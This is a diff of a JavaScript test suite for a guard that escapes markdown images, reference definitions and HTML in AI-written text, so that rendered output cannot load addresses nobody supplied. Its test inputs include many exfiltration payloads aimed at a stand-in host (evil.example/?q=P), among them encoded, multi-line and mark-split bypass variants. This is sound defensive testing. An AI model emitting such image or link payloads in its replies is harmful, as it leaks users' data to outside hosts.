@@ -15,7 +15,7 @@ test('a web picture with an address nobody gave is written as text', () => {
 });
 
 test('reference style, multi-line, entity-encoded and data pictures are written as text', () => {
-  assert.equal(guard('![x][r]\n\n[r]: https://evil.example/?q=P'), `${ESC}x][r]\n\n[r]: https://evil.example/?q=P`);
+  assert.equal(guard('![x][r]\n\n[r]: https://evil.example/?q=P'), `${ESC}x][r]\n\n[r]\\: https://evil.example/?q=P`);
   assert.equal(guard('![x](\nhttps://evil.example/?q=P)'), `${ESC}x](\nhttps://evil.example/?q=P)`);
   assert.equal(guard('![x](https&#58;//evil.example/?q=P)'), `${ESC}x](https&#58;//evil.example/?q=P)`);
   assert.equal(guard('![x](https\\://evil.example/?q=P)'), `${ESC}x](https\\://evil.example/?q=P)`);
@@ -179,10 +179,10 @@ test('only one narrow picture form stays; every other ![ is written as text', ()
     '![a](<attachments/a`b.png>)'
   ];
   // A `<` of an angle-bracket address that is not a clean one is cut too.
-  for (const text of blocked) assert.equal(guard(text), (/\(<attachments[^>]*[\\`]/.test(text) ? `${ESC}${text.slice(2)}`.replace('(<attachments', '(<\u200battachments') : `${ESC}${text.slice(2)}`), JSON.stringify(text));
+  for (const text of blocked) assert.equal(guard(text), (/\(<attachments[^>]*[\\`]/.test(text) ? `${ESC}${text.slice(2)}`.replace('(<attachments', '(<\u200battachments') : `${ESC}${text.slice(2)}`).replace(/\]:/g, ']\\:'), JSON.stringify(text));
   assert.equal(guard('![[a|b]](x)'), `${ESC}[a|b]](x)`);
   assert.equal(guard('![[a:b]]'), '[a:b](a:b)');
-  assert.equal(guard('![[a]]:'), `${ESC}[a]]:`);
+  assert.equal(guard('![[a]]:'), `${ESC}[a]]\\:`);
   assert.equal(guard('![[a]]['), `${ESC}[a]][`);
 });
 
@@ -245,7 +245,7 @@ test('a reference picture of the user stays when it is verbatim in the old text,
   }
   // A changed or new picture is still written as text; labels with a backslash, bracket, backtick or < fall back to the paragraph.
   const old = 'Intro ![a][r] tail.\n\n[r]: https://old.example/a.png';
-  assert.match(guardEditedRange('Intro ![b][r] EDITED.\n\n[r]: https://old.example/a.png', 14, 20, GIVEN, old), /\\!\[b\]\[r\]/);
+  assert.match(guardEditedRange('Intro ![b][r] EDITED.\n\n[r]: https://old.example/a.png', 6, 20, GIVEN, old), /\\!\[b\]\[r\]/);
   const odd = 'Intro ![a\\]][r] tail.';
   assert.match(edit('Intro ![a\\]][r] EDITED.', odd), /\\!\[a/);
 });
@@ -270,13 +270,67 @@ test('an edit cannot give a reference picture an address through a link definiti
   assert.equal(edit(`${pic}\n\n[r]: ${BAD}`, `${pic}\n\n[r : ${BAD}`), `${pic}\n\n[r]\\: ${BAD}`);
 });
 
-test('a definition stays alone where no reference picture can use it, and a footnote and an untouched paragraph always stay', () => {
-  // No `![` other than clean pictures and embeds: nothing to break.
+test('a definition an edit writes is always broken; a footnote and what the edit does not touch always stay', () => {
+  // Written by the edit: broken, whether or not the text holds a reference picture. Outside the edited range: it stays.
   const plain = 'See ![v](a.png) and ![[b.png]].\n\n[r]: https://new.example/x\n\n[^1]: a note';
-  assert.equal(edit(plain, 'old'), plain);
+  assert.equal(edit(plain, 'old'), plain.replace('[r]:', '[r]\\:'));
+  assert.equal(guardEditedRange(plain, 0, 3, GIVEN, 'old'), plain);
   // With a reference picture in the file: a footnote and a verbatim old paragraph stay; an edited definition does not.
   const doc = '![a][r]\n\n[^1]: note [x]: y\n\n[r]: https://old.example/a.png\n\nmore';
   assert.equal(guardEditedRange(doc, 0, 3, GIVEN, doc.replace('[^1]: note [x]: y', '[^1]: note')), doc);
   const same = '![a][r]\n\n[r]: https://old.example/a.png';
   assert.equal(guardEditedRange(same + ' ', 0, 1, GIVEN, same), same + ' ');
+});
+
+test('every `]:` of AI text is written `]\:` whatever the rest holds (a footnote at a line start excepted)', () => {
+  const E = 'https://evil.example/?q=P';
+  // A clean-looking picture cut short by another mark reads as a reference to a definition anywhere in the file.
+  for (const mark of ['==![a](x==.png)', '*![a](x*.png)', '**![a](x**.png)', '~~![a](x~~.png)', '_![a](x_(b).png)', '| h |\n|---|\n| ![a](x|.png) |', '^[![a](x].png)', '[l ![a](x](y).png)', '==![a](x.png "t==")'])
+    assert.equal(guard(`${mark}\n\n[a]: ${E}\n`), `${mark}\n\n[a]\\: ${E}\n`, mark);
+  // Other places a definition can sit: indented, in a quote, a callout, a list, a nested list, with a title or an angle address.
+  for (const line of [`   [a]: ${E}`, `> [a]: ${E}`, `> > [a]: ${E}`, `- [a]: ${E}`, `  - [a]: ${E}`, `1. [a]: ${E}`, `[a]: <${E}> "t"`, `[a]:\n${E}`, `> [!note]\n> [a]: ${E}`])
+    assert.equal(guard(`text\n${line}`).includes(']:'), false, line);
+  assert.equal(guard('x\n[^n]: a footnote [y]: z'), 'x\n[^n]: a footnote [y]\\: z');
+  assert.equal(guard('A footnote[^n] and [a]\\: done'), 'A footnote[^n] and [a]\\: done');
+  // The text between code and comments is no exception.
+  assert.equal(guard('%% [a]: x %%'), '%% [a]\\: x %%');
+});
+
+test('an edit never changes a character outside its own range, and refuses what it cannot judge inside it', () => {
+  const T = String.fromCharCode(96);
+  const fence = T + T + T;
+  const typo = text => {
+    const at = text.indexOf('teh');
+    return guardEditedRange(text.replace('teh', 'the'), at, at + 3, GIVEN, text);
+  };
+  for (const text of [
+    'teh <img src="a.png" width=300>',
+    '<img src="a.png" width=300> teh',
+    'teh <!-- my note -->',
+    'teh Map<String, Integer>',
+    `${fence}java\n// teh\nMap<String, List<Integer>> b;\nList<? extends Foo> a;\n${fence}`,
+    `${fence}jsx\n// teh\n<Foo bar={x} />\n${fence}`,
+    'teh ![see [1] fig](https://pic.example/a.png)',
+    '![see [1] fig](https://pic.example/a.png) teh',
+    'teh\n[r]: https://u.example/a.png\n\n![x][r]',
+    '![x][r]\n\n[r]: https://u.example/a.png\nteh',
+    '- teh\n  - ![a](https://pic.example/a.png)\n  - <img src=a.png>'
+  ])
+    assert.equal(typo(text), text.replace('teh', 'the'), text);
+  const swap = (old, find, replace, given = GIVEN) => {
+    const at = old.indexOf(find);
+    return guardEditedRange(old.slice(0, at) + replace + old.slice(at + find.length), at, at + replace.length, given, old);
+  };
+  // Cases that cannot be judged without changing the user's text outside the edit are refused.
+  assert.equal(swap('see ![a](https://u.example/a.png) x', 'a.png', '?q=P'), null, 'address swapped inside a picture');
+  assert.equal(swap('wow! end', ' end', `[a](${BAD}) end`), null, 'insert after a !');
+  assert.equal(swap('<img src="https://u.example/a.png" \nend', 'end', '> end'), null, 'insert that closes a tag');
+  assert.equal(swap(`![a](${BAD}\nend`, 'end', ') end'), null, 'insert that closes a picture');
+  assert.equal(swap('x\n[r]: https://u.example/a.png\ny', 'a.png', 'b.png'), null, 'definition address');
+  assert.equal(swap('x\n[r]: https://u.example/a.png\n![z][r]', '[r', '[q'), null, 'definition label');
+  // Inside its own range an edit is judged as before: a picture it writes loads nothing nobody gave.
+  assert.equal(swap('a b', 'b', `![x](${BAD})`), `a \\![x](${BAD})`);
+  assert.equal(swap('a b', 'b', `==![x](q==.png)\n\n[x]: ${BAD}`), `a ==![x](q==.png)\n\n[x]\\: ${BAD}`);
+  // A tag or picture the user's text holds verbatim stays inside the range too.
+  assert.equal(swap('<img src=a.png width=300> teh', '<img src=a.png width=300> teh', '<img src=a.png width=300> the'), '<img src=a.png width=300> the');
 });
